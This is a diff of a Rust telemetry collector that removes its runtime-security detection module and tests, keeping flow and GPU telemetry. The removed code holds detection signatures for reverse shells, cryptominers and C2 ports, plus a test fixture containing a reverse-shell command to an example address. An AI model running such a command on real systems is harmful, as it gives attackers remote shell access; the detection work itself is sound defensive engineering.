@@ -1,19 +1,16 @@
-//! Kiri Observe & Runtime Security collector inside `kiri-initd`.
+//! Kiri Observe telemetry collector inside `kiri-initd`.
 //!
-//! Combines three zero-sidecar Linux telemetry and defense layers:
+//! Combines two zero-sidecar Linux observability layers:
 //! - Zero-instrumentation L4 network flow mapping via `cgroup_skb` eBPF maps merged with
 //!   `/proc/net/tcp`, `/proc/net/udp`, and `/proc/<pid>` socket-inode + cgroup attribution.
-//! - Runtime syscall and process anomaly detection + active enforcement (`audit` / `enforce`)
-//!   covering built-in security rules (`KIRI-SEC-001`..`KIRI-SEC-007`) and declarative user rules.
 //! - Direct PCIe / sysfs / hwmon / DRM hardware GPU telemetry with optional `nvidia-smi` enrichment.
 #![cfg_attr(not(target_os = "linux"), allow(dead_code))]
 
 use crate::ebpf::{CgroupFlowCollector, FLOW_DIR_INGRESS, FlowKey, FlowValue};
-use kiri_node_config::{ObserveConfig, RuntimeSecurityConfig, RuntimeSecurityMode, SyscallRuleConfig};
+use kiri_node_config::ObserveConfig;
 use kiri_node_proto::NodeStatus;
 use kiri_node_proto::observe::{
-    AlertSeverity, FlowDirection, FlowVerdict, GpuTelemetrySample, HostMetricSample, NetworkFlow,
-    ObserveSnapshot, RuntimeSecurityAlert, SecurityAction,
+    FlowDirection, FlowVerdict, GpuTelemetrySample, HostMetricSample, NetworkFlow, ObserveSnapshot,
 };
 use std::collections::{HashMap, HashSet};
 use std::fs;
@@ -22,13 +19,6 @@ use std::path::Path;
 use std::time::{SystemTime, UNIX_EPOCH};
 
 const MAX_FLOWS_PER_SNAPSHOT: usize = 256;
-const CAP_SYS_PTRACE_BIT: u64 = 1u64 << 19;
-const CAP_SYS_ADMIN_BIT: u64 = 1u64 << 21;
-
-const INTERACTIVE_SHELLS: &[&str] = &["sh", "bash", "ash", "dash", "zsh"];
-const MODULE_TOOLS: &[&str] = &["insmod", "modprobe", "rmmod"];
-const SUSPICIOUS_PORTS: &[u16] = &[3333, 4444, 14444, 31337];
-const CLOUD_METADATA_IP: &str = "169.254.169.254";
 
 fn now_epoch_secs() -> u64 {
     SystemTime::now()
@@ -445,493 +435,6 @@ pub fn merge_ebpf_and_proc_flows(
     out
 }
 
-/// Persistent state across runtime security evaluation cycles.
-#[derive(Debug, Default)]
-pub struct SecurityEvalState {
-    pub machine_id: String,
-    pub hostname: String,
-    pub self_pid: u32,
-    pub seen_alerts: HashSet<(String, u32, String)>,
-    pub enforced_blocks: u64,
-    pub alert_seq: u64,
-}
-
-fn exe_basename(exe: &str) -> &str {
-    exe.rsplit('/').next().unwrap_or(exe)
-}
-
-fn is_allowlisted(cfg: &RuntimeSecurityConfig, comm: &str, exe: &str) -> bool {
-    let base = exe_basename(exe);
-    cfg.allowlist_comms
-        .iter()
-        .any(|allowed| allowed == comm || (!base.is_empty() && allowed == base))
-}
-
-fn matches_sensitive_path(path: &str) -> bool {
-    path == "/etc/shadow"
-        || path == "/var/lib/kiri/pki"
-        || path.starts_with("/var/lib/kiri/pki/")
-        || path == "/proc/kcore"
-        || path == "/dev/mem"
-}
-
-fn matches_miner_or_revshell(comm: &str, cmdline: &str) -> Option<&'static str> {
-    let comm_low = comm.to_ascii_lowercase();
-    let cmd_low = cmdline.to_ascii_lowercase();
-    if comm_low.contains("xmrig") || cmd_low.contains("xmrig") {
-        return Some("xmrig");
-    }
-    ["/dev/tcp/", "nc -e", "ncat -e", "bash -i"]
-        .into_iter()
-        .find(|&sig| cmdline.contains(sig))
-}
-
-fn should_enforce(cfg: &RuntimeSecurityConfig, severity: AlertSeverity, rule_action: Option<&str>) -> bool {
-    if let Some(act) = rule_action {
-        let lower = act.trim().to_ascii_lowercase();
-        if lower == "alert" {
-            return false;
-        }
-        if lower == "block" {
-            return true;
-        }
-    }
-    cfg.mode == RuntimeSecurityMode::Enforce
-        && matches!(severity, AlertSeverity::Critical | AlertSeverity::High)
-}
-
-#[cfg(target_os = "linux")]
-fn sigkill_pid(pid: u32) -> bool {
-    if pid <= 1 || pid == std::process::id() {
-        return false;
-    }
-    let Ok(raw_pid) = i32::try_from(pid) else {
-        return false;
-    };
-    const SIGKILL: i32 = 9;
-    unsafe extern "C" {
-        fn kill(pid: i32, sig: i32) -> i32;
-    }
-    // SAFETY: `raw_pid` is validated (> 1 and != self), and `SIGKILL` (9) is a valid POSIX signal.
-    unsafe { kill(raw_pid, SIGKILL) == 0 }
-}
-
-#[cfg(not(target_os = "linux"))]
-fn sigkill_pid(_pid: u32) -> bool {
-    false
-}
-
-struct PendingAlert {
-    rule_id: String,
-    severity: AlertSeverity,
-    syscall: String,
-    pid: u32,
-    ppid: u32,
-    uid: u32,
-    comm: String,
-    exe: String,
-    cmdline: String,
-    container_id: Option<String>,
-    target_path: Option<String>,
-    detail: String,
-    rule_action: Option<String>,
-}
-
-fn evaluate_custom_rule_on_proc(
-    rule: &SyscallRuleConfig,
-    proc: &ObservedProcess,
-    proc_flows: &[&NetworkFlow],
-) -> Option<PendingAlert> {
-    if rule.comm_pattern.is_none()
-        && rule.cmdline_pattern.is_none()
-        && rule.path_prefix.is_none()
-        && rule.dst_port.is_none()
-    {
-        return None;
-    }
-    if rule.container_only && proc.container_id.is_none() {
-        return None;
-    }
-    if let Some(ref pat) = rule.comm_pattern {
-        let base = exe_basename(&proc.exe);
-        if !proc.comm.contains(pat.as_str()) && !base.contains(pat.as_str()) {
-            return None;
-        }
-    }
-    if let Some(ref pat) = rule.cmdline_pattern
-        && !proc.cmdline.contains(pat.as_str())
-    {
-        return None;
-    }
-    let mut target_path = None;
-    if let Some(ref prefix) = rule.path_prefix {
-        let matched = proc.open_files.iter().find(|p| p.starts_with(prefix.as_str()))?;
-        target_path = Some(matched.clone());
-    }
-    if let Some(port) = rule.dst_port {
-        let matched_flow = proc_flows.iter().find(|f| f.dst_port == port)?;
-        if target_path.is_none() {
-            target_path = Some(format!("{}:{}", matched_flow.dst_ip, matched_flow.dst_port));
-        }
-    }
-    let syscall = if rule.path_prefix.is_some() {
-        "openat"
-    } else if rule.dst_port.is_some() {
-        "connect"
-    } else {
-        "execve"
-    };
-    let severity = AlertSeverity::parse_str(&rule.severity).unwrap_or(AlertSeverity::High);
-    Some(PendingAlert {
-        rule_id: rule.id.clone(),
-        severity,
-        syscall: syscall.to_string(),
-        pid: proc.pid,
-        ppid: proc.ppid,
-        uid: proc.uid,
-        comm: proc.comm.clone(),
-        exe: proc.exe.clone(),
-        cmdline: proc.cmdline.clone(),
-        container_id: proc.container_id.clone(),
-        target_path,
-        detail: rule.description.clone(),
-        rule_action: rule.action.clone(),
-    })
-}
-
-/// Evaluates observed processes and network flows against built-in (`KIRI-SEC-001`..`KIRI-SEC-007`)
-/// and custom runtime security rules.
-///
-/// PID 1 and `state.self_pid` are never matched or terminated. Already-reported `(rule_id, pid, comm)`
-/// tuples are deduplicated via `state.seen_alerts`. When enforcement is active, `enforce_kill(pid)`
-/// is invoked and successful kills increment `state.enforced_blocks`.
-pub fn evaluate_processes<F>(
-    cfg: &RuntimeSecurityConfig,
-    procs: &[ObservedProcess],
-    flows: &[NetworkFlow],
-    now: u64,
-    state: &mut SecurityEvalState,
-    mut enforce_kill: F,
-) -> Vec<RuntimeSecurityAlert>
-where
-    F: FnMut(u32) -> bool,
-{
-    if !cfg.enabled {
-        return Vec::new();
-    }
-
-    // Index processes by PID and flows by PID.
-    let mut proc_by_pid: HashMap<u32, &ObservedProcess> = HashMap::with_capacity(procs.len());
-    let mut flows_by_pid: HashMap<u32, Vec<&NetworkFlow>> = HashMap::new();
-    for p in procs {
-        proc_by_pid.insert(p.pid, p);
-    }
-    for f in flows {
-        if f.pid > 0 {
-            flows_by_pid.entry(f.pid).or_default().push(f);
-        }
-    }
-
-    let mut pending: Vec<PendingAlert> = Vec::new();
-
-    // Per-process rule checks.
-    for proc in procs {
-        if proc.pid <= 1 || proc.pid == state.self_pid {
-            continue;
-        }
-        if is_allowlisted(cfg, &proc.comm, &proc.exe) {
-            continue;
-        }
-        let base = exe_basename(&proc.exe);
-
-        if cfg.builtin_rules {
-            // KIRI-SEC-001: Interactive shell spawned inside a container cgroup.
-            if proc.container_id.is_some()
-                && (INTERACTIVE_SHELLS.contains(&proc.comm.as_str()) || INTERACTIVE_SHELLS.contains(&base))
-            {
-                pending.push(PendingAlert {
-                    rule_id: "KIRI-SEC-001".into(),
-                    severity: AlertSeverity::Critical,
-                    syscall: "execve".into(),
-                    pid: proc.pid,
-                    ppid: proc.ppid,
-                    uid: proc.uid,
-                    comm: proc.comm.clone(),
-                    exe: proc.exe.clone(),
-                    cmdline: proc.cmdline.clone(),
-                    container_id: proc.container_id.clone(),
-                    target_path: None,
-                    detail: format!(
-                        "interactive shell '{}' spawned inside container {}",
-                        proc.comm,
-                        proc.container_id.as_deref().unwrap_or("unknown")
-                    ),
-                    rule_action: None,
-                });
-            }
-
-            // KIRI-SEC-002: Sensitive credential or raw kernel memory file opened by non-PID1 process.
-            if let Some(sensitive) = proc.open_files.iter().find(|p| matches_sensitive_path(p)) {
-                pending.push(PendingAlert {
-                    rule_id: "KIRI-SEC-002".into(),
-                    severity: AlertSeverity::Critical,
-                    syscall: "openat".into(),
-                    pid: proc.pid,
-                    ppid: proc.ppid,
-                    uid: proc.uid,
-                    comm: proc.comm.clone(),
-                    exe: proc.exe.clone(),
-                    cmdline: proc.cmdline.clone(),
-                    container_id: proc.container_id.clone(),
-                    target_path: Some(sensitive.clone()),
-                    detail: format!("sensitive file '{}' opened by process '{}'", sensitive, proc.comm),
-                    rule_action: None,
-                });
-            }
-
-            // KIRI-SEC-003: Kernel module load/unload tool executed by non-PID1 process.
-            if MODULE_TOOLS.contains(&proc.comm.as_str()) || MODULE_TOOLS.contains(&base) {
-                pending.push(PendingAlert {
-                    rule_id: "KIRI-SEC-003".into(),
-                    severity: AlertSeverity::Critical,
-                    syscall: "finit_module".into(),
-                    pid: proc.pid,
-                    ppid: proc.ppid,
-                    uid: proc.uid,
-                    comm: proc.comm.clone(),
-                    exe: proc.exe.clone(),
-                    cmdline: proc.cmdline.clone(),
-                    container_id: proc.container_id.clone(),
-                    target_path: None,
-                    detail: format!("kernel module utility '{}' executed by non-PID1 process", proc.comm),
-                    rule_action: None,
-                });
-            }
-
-            // KIRI-SEC-004: Active ptrace debugger / memory injection attached to monitored process.
-            if proc.tracer_pid != 0 {
-                pending.push(PendingAlert {
-                    rule_id: "KIRI-SEC-004".into(),
-                    severity: AlertSeverity::High,
-                    syscall: "ptrace".into(),
-                    pid: proc.pid,
-                    ppid: proc.ppid,
-                    uid: proc.uid,
-                    comm: proc.comm.clone(),
-                    exe: proc.exe.clone(),
-                    cmdline: proc.cmdline.clone(),
-                    container_id: proc.container_id.clone(),
-                    target_path: None,
-                    detail: format!(
-                        "process '{}' (pid {}) is being traced by TracerPid {}",
-                        proc.comm, proc.pid, proc.tracer_pid
-                    ),
-                    rule_action: None,
-                });
-            }
-
-            // KIRI-SEC-005: Cryptominer or reverse-shell signature.
-            if let Some(sig) = matches_miner_or_revshell(&proc.comm, &proc.cmdline) {
-                pending.push(PendingAlert {
-                    rule_id: "KIRI-SEC-005".into(),
-                    severity: AlertSeverity::High,
-                    syscall: "execve".into(),
-                    pid: proc.pid,
-                    ppid: proc.ppid,
-                    uid: proc.uid,
-                    comm: proc.comm.clone(),
-                    exe: proc.exe.clone(),
-                    cmdline: proc.cmdline.clone(),
-                    container_id: proc.container_id.clone(),
-                    target_path: None,
-                    detail: format!("cryptominer or reverse-shell signature '{}' detected in '{}'", sig, proc.comm),
-                    rule_action: None,
-                });
-            }
-
-            // KIRI-SEC-007: Unexpected CAP_SYS_ADMIN or CAP_SYS_PTRACE inside a container cgroup.
-            if proc.container_id.is_some() && (proc.cap_eff & (CAP_SYS_ADMIN_BIT | CAP_SYS_PTRACE_BIT)) != 0 {
-                let mut caps = Vec::new();
-                if (proc.cap_eff & CAP_SYS_ADMIN_BIT) != 0 {
-                    caps.push("CAP_SYS_ADMIN");
-                }
-                if (proc.cap_eff & CAP_SYS_PTRACE_BIT) != 0 {
-                    caps.push("CAP_SYS_PTRACE");
-                }
-                pending.push(PendingAlert {
-                    rule_id: "KIRI-SEC-007".into(),
-                    severity: AlertSeverity::High,
-                    syscall: "setuid".into(),
-                    pid: proc.pid,
-                    ppid: proc.ppid,
-                    uid: proc.uid,
-                    comm: proc.comm.clone(),
-                    exe: proc.exe.clone(),
-                    cmdline: proc.cmdline.clone(),
-                    container_id: proc.container_id.clone(),
-                    target_path: None,
-                    detail: format!(
-                        "container process '{}' holds privileged effective capabilities: {}",
-                        proc.comm,
-                        caps.join(", ")
-                    ),
-                    rule_action: None,
-                });
-            }
-        }
-
-        // Custom declarative rules against this process.
-        let pflows = flows_by_pid.get(&proc.pid).map(Vec::as_slice).unwrap_or(&[]);
-        for rule in &cfg.rules {
-            if let Some(alert) = evaluate_custom_rule_on_proc(rule, proc, pflows) {
-                pending.push(alert);
-            }
-        }
-    }
-
-    // Flow-based built-in rule (KIRI-SEC-006): suspicious outbound ports or cloud metadata from container.
-    if cfg.builtin_rules {
-        for flow in flows {
-            if flow.direction != FlowDirection::Egress {
-                continue;
-            }
-            if flow.pid == 1 || (flow.pid != 0 && flow.pid == state.self_pid) {
-                continue;
-            }
-            let proc = proc_by_pid.get(&flow.pid).copied();
-            let comm = proc.map_or(flow.process_name.as_str(), |p| p.comm.as_str());
-            let exe = proc.map_or("", |p| p.exe.as_str());
-            if !comm.is_empty() && is_allowlisted(cfg, comm, exe) {
-                continue;
-            }
-            let container_id = flow
-                .container_id
-                .clone()
-                .or_else(|| proc.and_then(|p| p.container_id.clone()));
-
-            let bad_port = SUSPICIOUS_PORTS.contains(&flow.dst_port);
-            let metadata_from_container = flow.dst_ip == CLOUD_METADATA_IP && container_id.is_some();
-            if bad_port || metadata_from_container {
-                let reason = if metadata_from_container {
-                    format!(
-                        "container {} connected to cloud metadata endpoint {}:{}",
-                        container_id.as_deref().unwrap_or("unknown"),
-                        flow.dst_ip,
-                        flow.dst_port
-                    )
-                } else {
-                    format!(
-                        "outbound {} connection to high-risk C2/mining port {}:{}",
-                        flow.proto, flow.dst_ip, flow.dst_port
-                    )
-                };
-                pending.push(PendingAlert {
-                    rule_id: "KIRI-SEC-006".into(),
-                    severity: AlertSeverity::Medium,
-                    syscall: "connect".into(),
-                    pid: flow.pid,
-                    ppid: proc.map_or(0, |p| p.ppid),
-                    uid: proc.map_or(0, |p| p.uid),
-                    comm: comm.to_string(),
-                    exe: exe.to_string(),
-                    cmdline: proc.map(|p| p.cmdline.clone()).unwrap_or_default(),
-                    container_id,
-                    target_path: Some(format!("{}:{}", flow.dst_ip, flow.dst_port)),
-                    detail: reason,
-                    rule_action: None,
-                });
-            }
-        }
-    }
-
-    // Also handle port-only custom rules for flows whose PID wasn't in `procs`.
-    for rule in &cfg.rules {
-        if rule.comm_pattern.is_none()
-            && rule.cmdline_pattern.is_none()
-            && rule.path_prefix.is_none()
-            && let Some(port) = rule.dst_port
-        {
-            for flow in flows {
-                if flow.dst_port != port {
-                    continue;
-                }
-                if flow.pid > 0 && proc_by_pid.contains_key(&flow.pid) {
-                    continue;
-                }
-                if flow.pid == 1 || (flow.pid != 0 && flow.pid == state.self_pid) {
-                    continue;
-                }
-                if rule.container_only && flow.container_id.is_none() {
-                    continue;
-                }
-                if !flow.process_name.is_empty() && is_allowlisted(cfg, &flow.process_name, "") {
-                    continue;
-                }
-                let severity = AlertSeverity::parse_str(&rule.severity).unwrap_or(AlertSeverity::High);
-                pending.push(PendingAlert {
-                    rule_id: rule.id.clone(),
-                    severity,
-                    syscall: "connect".into(),
-                    pid: flow.pid,
-                    ppid: 0,
-                    uid: 0,
-                    comm: flow.process_name.clone(),
-                    exe: String::new(),
-                    cmdline: String::new(),
-                    container_id: flow.container_id.clone(),
-                    target_path: Some(format!("{}:{}", flow.dst_ip, flow.dst_port)),
-                    detail: rule.description.clone(),
-                    rule_action: rule.action.clone(),
-                });
-            }
-        }
-    }
-
-    // Deduplicate and apply enforcement.
-    let mut emitted = Vec::new();
-    for item in pending {
-        let dedup_key = (item.rule_id.clone(), item.pid, item.comm.clone());
-        if !state.seen_alerts.insert(dedup_key) {
-            continue;
-        }
-        let enforce = should_enforce(cfg, item.severity, item.rule_action.as_deref());
-        let action = if enforce && item.pid > 1 && item.pid != state.self_pid {
-            if enforce_kill(item.pid) {
-                state.enforced_blocks += 1;
-                SecurityAction::Killed
-            } else {
-                SecurityAction::Alerted
-            }
-        } else {
-            SecurityAction::Alerted
-        };
-
-        state.alert_seq += 1;
-        emitted.push(RuntimeSecurityAlert {
-            id: format!("sec-{now}-{}", state.alert_seq),
-            epoch_secs: now,
-            machine_id: state.machine_id.clone(),
-            hostname: state.hostname.clone(),
-            rule_id: item.rule_id,
-            severity: item.severity,
-            action,
-            syscall: item.syscall,
-            pid: item.pid,
-            ppid: item.ppid,
-            uid: item.uid,
-            comm: item.comm,
-            exe: item.exe,
-            cmdline: item.cmdline,
-            container_id: item.container_id,
-            target_path: item.target_path,
-            detail: item.detail,
-            acknowledged: false,
-        });
-    }
-
-    emitted
-}
-
 // ---------------------------------------------------------------------------------------------
 // Real Linux Hardware GPU Telemetry (sysfs PCIe + hwmon + DRM + optional nvidia-smi)
 // ---------------------------------------------------------------------------------------------
@@ -1251,13 +754,12 @@ fn query_nvidia_smi_bounded() -> Option<String> {
 // Top-level ObserveCollector
 // ---------------------------------------------------------------------------------------------
 
-/// Stateful observability and runtime security collector owned by `kiri-initd`'s Fleet agent.
+/// Stateful observability collector owned by `kiri-initd`'s Fleet agent.
 #[derive(Debug)]
 pub struct ObserveCollector {
     config: ObserveConfig,
     flow_collector: Option<CgroupFlowCollector>,
     ebpf_attempted: bool,
-    eval_state: SecurityEvalState,
 }
 
 impl ObserveCollector {
@@ -1267,10 +769,6 @@ impl ObserveCollector {
             config,
             flow_collector: None,
             ebpf_attempted: false,
-            eval_state: SecurityEvalState {
-                self_pid: std::process::id(),
-                ..Default::default()
-            },
         }
     }
 
@@ -1312,12 +810,12 @@ impl ObserveCollector {
         }
     }
 
-    /// Collects one complete [`ObserveSnapshot`] covering host metrics, network flows, GPU
-    /// telemetry, and runtime security alerts.
+    /// Collects one complete [`ObserveSnapshot`] covering host metrics, network flows, and GPU
+    /// telemetry.
     pub fn collect(
         &mut self,
-        hostname: &str,
-        machine_id: &str,
+        _hostname: &str,
+        _machine_id: &str,
         status: &NodeStatus,
         wg_rx: u64,
         wg_tx: u64,
@@ -1326,8 +824,7 @@ impl ObserveCollector {
         let now = now_epoch_secs();
         self.ensure_ebpf_attached();
 
-        let need_procs = self.config.ebpf_flows || self.config.runtime_security.enabled;
-        let procs = if need_procs {
+        let procs = if self.config.ebpf_flows {
             scan_proc_processes(Path::new("/proc"))
         } else {
             Vec::new()
@@ -1361,22 +858,6 @@ impl ObserveCollector {
                 apply_nvidia_smi_csv(&mut gpus, &csv);
             }
             gpus
-        } else {
-            Vec::new()
-        };
-
-        let security_alerts = if self.config.runtime_security.enabled {
-            self.eval_state.hostname = hostname.to_string();
-            self.eval_state.machine_id = machine_id.to_string();
-            self.eval_state.self_pid = std::process::id();
-            evaluate_processes(
-                &self.config.runtime_security,
-                &procs,
-                &network_flows,
-                now,
-                &mut self.eval_state,
-                sigkill_pid,
-            )
         } else {
             Vec::new()
         };
@@ -1421,25 +902,16 @@ impl ObserveCollector {
             "proc-net".to_string()
         };
 
-        let security_mode = if !self.config.runtime_security.enabled {
-            "disabled".to_string()
-        } else {
-            match self.config.runtime_security.mode {
-                RuntimeSecurityMode::Audit => "audit".to_string(),
-                RuntimeSecurityMode::Enforce => "enforce".to_string(),
-            }
-        };
-
         ObserveSnapshot {
             collected_epoch_secs: now,
             ebpf_active,
             collector_mode,
-            security_mode,
+            security_mode: "disabled".to_string(),
             host_metrics,
             network_flows,
             gpu_metrics,
-            security_alerts,
-            sec_enforced_blocks: self.eval_state.enforced_blocks,
+            security_alerts: Vec::new(),
+            sec_enforced_blocks: 0,
         }
     }
 }
@@ -1587,213 +1059,6 @@ mod tests {
     }
 
     #[test]
-    fn evaluates_all_builtin_rules_and_respects_pid1_self_allowlist_and_dedup() {
-        let cfg = RuntimeSecurityConfig {
-            enabled: true,
-            mode: RuntimeSecurityMode::Audit,
-            builtin_rules: true,
-            rules: Vec::new(),
-            allowlist_comms: vec!["approved-diag".into()],
-        };
-        let procs = vec![
-            // PID 1 and self PID must never trigger alerts.
-            ObservedProcess {
-                pid: 1,
-                comm: "insmod".into(),
-                open_files: vec!["/etc/shadow".into()],
-                ..Default::default()
-            },
-            ObservedProcess {
-                pid: 999, // self_pid
-                comm: "bash".into(),
-                container_id: Some("c0".into()),
-                ..Default::default()
-            },
-            // Allowlisted process must be skipped.
-            ObservedProcess {
-                pid: 100,
-                comm: "approved-diag".into(),
-                open_files: vec!["/etc/shadow".into()],
-                ..Default::default()
-            },
-            // KIRI-SEC-001: interactive shell inside container.
-            ObservedProcess {
-                pid: 201,
-                comm: "bash".into(),
-                exe: "/bin/bash".into(),
-                container_id: Some("ctr-web".into()),
-                ..Default::default()
-            },
-            // KIRI-SEC-002: sensitive file open.
-            ObservedProcess {
-                pid: 202,
-                comm: "cat".into(),
-                open_files: vec!["/var/lib/kiri/pki/ca.key".into()],
-                ..Default::default()
-            },
-            // KIRI-SEC-003: module loading utility.
-            ObservedProcess {
-                pid: 203,
-                comm: "modprobe".into(),
-                exe: "/sbin/modprobe".into(),
-                ..Default::default()
-            },
-            // KIRI-SEC-004: ptrace debugger attached.
-            ObservedProcess {
-                pid: 204,
-                comm: "nginx".into(),
-                tracer_pid: 555,
-                ..Default::default()
-            },
-            // KIRI-SEC-005: cryptominer / reverse shell.
-            ObservedProcess {
-                pid: 205,
-                comm: "worker".into(),
-                cmdline: "sh -c bash -i >& /dev/tcp/1.2.3.4/4444".into(),
-                ..Default::default()
-            },
-            // KIRI-SEC-007: privileged capabilities inside container.
-            ObservedProcess {
-                pid: 207,
-                comm: "app".into(),
-                cap_eff: CAP_SYS_ADMIN_BIT | CAP_SYS_PTRACE_BIT,
-                container_id: Some("ctr-priv".into()),
-                ..Default::default()
-            },
-        ];
-        let flows = vec![
-            // KIRI-SEC-006: high-risk port.
-            NetworkFlow {
-                src_ip: "10.0.0.5".into(),
-                src_port: 54321,
-                dst_ip: "198.51.100.9".into(),
-                dst_port: 3333,
-                proto: "tcp".into(),
-                direction: FlowDirection::Egress,
-                packets: 3,
-                bytes: 300,
-                dropped_packets: 0,
-                pid: 205,
-                process_name: "worker".into(),
-                container_id: None,
-                verdict: FlowVerdict::Allow,
-                last_seen_epoch_secs: 1000,
-            },
-            // KIRI-SEC-006: cloud metadata from container.
-            NetworkFlow {
-                src_ip: "10.0.0.6".into(),
-                src_port: 54322,
-                dst_ip: "169.254.169.254".into(),
-                dst_port: 80,
-                proto: "tcp".into(),
-                direction: FlowDirection::Egress,
-                packets: 1,
-                bytes: 120,
-                dropped_packets: 0,
-                pid: 207,
-                process_name: "app".into(),
-                container_id: Some("ctr-priv".into()),
-                verdict: FlowVerdict::Allow,
-                last_seen_epoch_secs: 1000,
-            },
-        ];
-
-        let mut state = SecurityEvalState {
-            machine_id: "km-test".into(),
-            hostname: "node-1".into(),
-            self_pid: 999,
-            ..Default::default()
-        };
-        let alerts = evaluate_processes(&cfg, &procs, &flows, 1000, &mut state, |_| true);
-        let ids: Vec<&str> = alerts.iter().map(|a| a.rule_id.as_str()).collect();
-        for expected in [
-            "KIRI-SEC-001",
-            "KIRI-SEC-002",
-            "KIRI-SEC-003",
-            "KIRI-SEC-004",
-            "KIRI-SEC-005",
-            "KIRI-SEC-006",
-            "KIRI-SEC-007",
-        ] {
-            assert!(ids.contains(&expected), "missing rule {expected} in {ids:?}");
-        }
-        assert!(alerts.iter().all(|a| a.action == SecurityAction::Alerted));
-        assert!(alerts.iter().all(|a| a.pid != 1 && a.pid != 999 && a.pid != 100));
-        assert_eq!(state.enforced_blocks, 0);
-
-        // Re-running with the same processes deduplicates every alert.
-        let second = evaluate_processes(&cfg, &procs, &flows, 1005, &mut state, |_| true);
-        assert!(second.is_empty(), "expected dedup, got {second:?}");
-    }
-
-    #[test]
-    fn enforce_mode_and_custom_block_rules_kill_matching_processes() {
-        let cfg = RuntimeSecurityConfig {
-            enabled: true,
-            mode: RuntimeSecurityMode::Enforce,
-            builtin_rules: true,
-            rules: vec![SyscallRuleConfig {
-                id: "CUSTOM-001".into(),
-                description: "Block curl to forbidden admin port".into(),
-                severity: "medium".into(),
-                comm_pattern: Some("curl".into()),
-                cmdline_pattern: None,
-                path_prefix: None,
-                dst_port: Some(9090),
-                container_only: false,
-                action: Some("block".into()),
-            }],
-            allowlist_comms: Vec::new(),
-        };
-        let procs = vec![
-            ObservedProcess {
-                pid: 301,
-                comm: "sh".into(),
-                container_id: Some("ctr-a".into()),
-                ..Default::default()
-            },
-            ObservedProcess {
-                pid: 302,
-                comm: "curl".into(),
-                cmdline: "curl http://10.0.0.1:9090".into(),
-                ..Default::default()
-            },
-        ];
-        let flows = vec![NetworkFlow {
-            src_ip: "10.0.0.2".into(),
-            src_port: 50000,
-            dst_ip: "10.0.0.1".into(),
-            dst_port: 9090,
-            proto: "tcp".into(),
-            direction: FlowDirection::Egress,
-            packets: 1,
-            bytes: 64,
-            dropped_packets: 0,
-            pid: 302,
-            process_name: "curl".into(),
-            container_id: None,
-            verdict: FlowVerdict::Allow,
-            last_seen_epoch_secs: 2000,
-        }];
-
-        let mut killed = Vec::new();
-        let mut state = SecurityEvalState {
-            machine_id: "km-enforce".into(),
-            hostname: "node-2".into(),
-            self_pid: 999,
-            ..Default::default()
-        };
-        let alerts = evaluate_processes(&cfg, &procs, &flows, 2000, &mut state, |pid| {
-            killed.push(pid);
-            true
-        });
-        assert_eq!(alerts.len(), 2);
-        assert_eq!(killed, vec![301, 302]);
-        assert!(alerts.iter().all(|a| a.action == SecurityAction::Killed));
-        assert_eq!(state.enforced_blocks, 2);
-    }
-
-    #[test]
     fn collects_nvidia_and_amd_gpu_telemetry_from_fake_sysfs_tree() {
         let root = std::env::temp_dir().join(format!("kiri-observe-gpu-test-{}", std::process::id()));
         let _ = fs::remove_dir_all(&root);
@@ -1893,7 +1158,7 @@ mod tests {
             workloads: Vec::new(),
         };
         let snap = collector.collect("edge-1", "km-1234", &status, 4096, 8192, 3);
-        assert_eq!(snap.security_mode, "audit");
+        assert_eq!(snap.security_mode, "disabled");
         assert_eq!(snap.host_metrics.mem_used_kib, 400_000);
         assert_eq!(snap.host_metrics.rx_bytes, 4096);
         assert_eq!(snap.host_metrics.tx_bytes, 8192);
@@ -1902,10 +1167,6 @@ mod tests {
 
         let disabled = ObserveConfig {
             ebpf_flows: false,
-            runtime_security: RuntimeSecurityConfig {
-                enabled: false,
-                ..Default::default()
-            },
             ..Default::default()
         };
         collector.update_config(disabled);
@@ -1922,6 +1183,6 @@ mod tests {
         assert_eq!(fields.ppid, 120);
         assert_eq!(fields.uid, 0);
         assert_eq!(fields.tracer_pid, 4321);
-        assert_eq!(fields.cap_eff, CAP_SYS_ADMIN_BIT | CAP_SYS_PTRACE_BIT);
+        assert_eq!(fields.cap_eff, (1u64 << 21) | (1u64 << 19));
     }
 }
